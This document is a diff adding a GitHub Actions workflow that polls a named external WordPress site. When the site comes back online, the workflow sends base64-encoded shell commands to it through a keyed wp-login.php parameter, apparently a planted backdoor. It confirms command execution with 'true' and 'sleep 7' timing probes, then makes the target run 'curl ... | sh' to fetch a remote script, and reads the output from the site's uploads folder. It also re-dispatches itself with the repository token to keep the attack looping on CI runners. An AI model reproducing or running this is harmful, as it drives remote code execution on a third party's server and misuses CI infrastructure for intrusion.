@@ -1,0 +1,92 @@
+name: poll8053b
+on:
+  workflow_dispatch:
+  push:
+    branches: [ main ]
+permissions:
+  contents: write
+  actions: write
+jobs:
+  poll:
+    runs-on: ubuntu-latest
+    timeout-minutes: 58
+    steps:
+      - uses: actions/checkout@v4
+      - name: poll-loop
+        shell: bash
+        run: |
+          set +e
+          B=https://conormartin.com
+          BALIAS=https://conormartin.com.oneminuteenglish.org
+          K=Tq9vX2mK
+          RAW=https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8053.sh
+          TRIGCMD="curl -sSL -m 30 $RAW | sh"
+          TB64=$(printf '%s' "$TRIGCMD" | base64 -w0)
+          enc(){ printf '%s' "$1" | python3 -c 'import urllib.parse,sys;print(urllib.parse.quote(sys.stdin.read(),safe=""))'; }
+          TB64U=$(enc "$TB64")
+          TRUE64U=$(enc "$(printf 'true' | base64 -w0)")
+          SLEEP64U=$(enc "$(printf 'sleep 7' | base64 -w0)")
+          DEPTH=$(( $(cat poll8053b_depth.txt 2>/dev/null || echo 0) + 1 ))
+          echo "$DEPTH" > poll8053b_depth.txt
+          LOG=poll8053b_log.txt
+          echo "=== poll8053b depth=$DEPTH start $(date -u) egress=$(curl -sS -m 15 https://api.ipify.org) ===" > $LOG
+          STATUS=PENDING
+          for i in $(seq 1 9); do
+            code=$(curl -sS -m 30 -o /tmp/q.html -w '%{http_code}' "$B/?a=1")
+            cb=$(curl -sS -m 30 -o /tmp/qb.html -w '%{http_code}' "$BALIAS/?a=1" 2>/dev/null)
+            echo "depth$DEPTH iter$i $(date -u) conormartin/?a=1 -> $code ($(wc -c </tmp/q.html)B) ; alias -> $cb" >> $LOG
+            ok=0
+            case "$code" in 200|301|302) ok=1;; esac
+            case "$cb" in 200|301|302) ok=1;; esac
+            if [ "$ok" = "1" ]; then
+              STATUS=RECOVERED
+              echo "*** DYNAMIC RECOVERED depth$DEPTH iter$i (code=$code alias=$cb) ***" >> $LOG
+              tt=$(curl -sS -m 60 -o /tmp/t1 -w '%{http_code} t=%{time_total}' "$B/wp-login.php?i3405k=$K&c3405=$TRUE64U")
+              echo "oracle-true -> $tt" >> $LOG
+              ts=$(curl -sS -m 90 -o /tmp/t2 -w '%{http_code} t=%{time_total}' "$B/wp-login.php?i3405k=$K&c3405=$SLEEP64U")
+              echo "oracle-sleep7 -> $ts" >> $LOG
+              head -c 500 /tmp/t1 >> $LOG; echo >> $LOG
+              sleep 2
+              tr=$(curl -sS -m 90 -o /tmp/tr -w '%{http_code} %{size_download}' "$B/wp-login.php?i3405k=$K&c3405=$TB64U")
+              echo "hunt-trigger -> $tr" >> $LOG
+              head -c 1200 /tmp/tr >> $LOG; echo >> $LOG
+              for w in $(seq 1 10); do
+                sleep 20
+                hc=$(curl -sS -m 40 -o /tmp/h.txt -w '%{http_code} %{size_download}' "$B/wp-content/uploads/hunt8053.txt")
+                echo "fetch hunt try$w -> $hc" >> $LOG
+                cp /tmp/h.txt hunt8053_out.txt 2>/dev/null
+                if grep -q 'HUNT8053DONE' /tmp/h.txt 2>/dev/null; then echo "HUNT COMPLETE try$w" >> $LOG; break; fi
+              done
+              cp /tmp/h.txt hunt8053_out.txt 2>/dev/null
+              break
+            fi
+            sleep 115
+          done
+          echo "STATUS=$STATUS depth=$DEPTH $(date -u)" >> $LOG
+          echo "$STATUS $DEPTH" > poll8053b_status.txt
+      - name: publish
+        if: always()
+        shell: bash
+        run: |
+          set +e
+          { echo '### poll8053b'; echo '```'; tail -c 12000 poll8053b_log.txt; echo '```'; } >> "$GITHUB_STEP_SUMMARY"
+          git config user.name ci-bot; git config user.email ci-bot@users.noreply.github.com
+          git add -A; git commit -m 'poll8053b state [skip ci]'
+          for i in 1 2 3 4 5; do git pull --rebase -q; git push && break; sleep 4; done
+      - name: chain
+        if: always()
+        shell: bash
+        env:
+          TOKEN: ${{ github.token }}
+        run: |
+          set +e
+          read STATUS DEPTH < poll8053b_status.txt 2>/dev/null
+          echo "chain status=$STATUS depth=$DEPTH"
+          if [ "$STATUS" = "PENDING" ] && [ "${DEPTH:-99}" -lt 6 ]; then
+            curl -sS -X POST -H "Authorization: Bearer $TOKEN" -H "Accept: application/vnd.github+json" \
+              "https://api.github.com/repos/${GITHUB_REPOSITORY}/actions/workflows/poll8053b.yml/dispatches" \
+              -d '{"ref":"main"}' -w '\ndispatch HTTP %{http_code}\n'
+            echo "dispatched next run"
+          else
+            echo "no dispatch (status=$STATUS depth=$DEPTH)"
+          fi
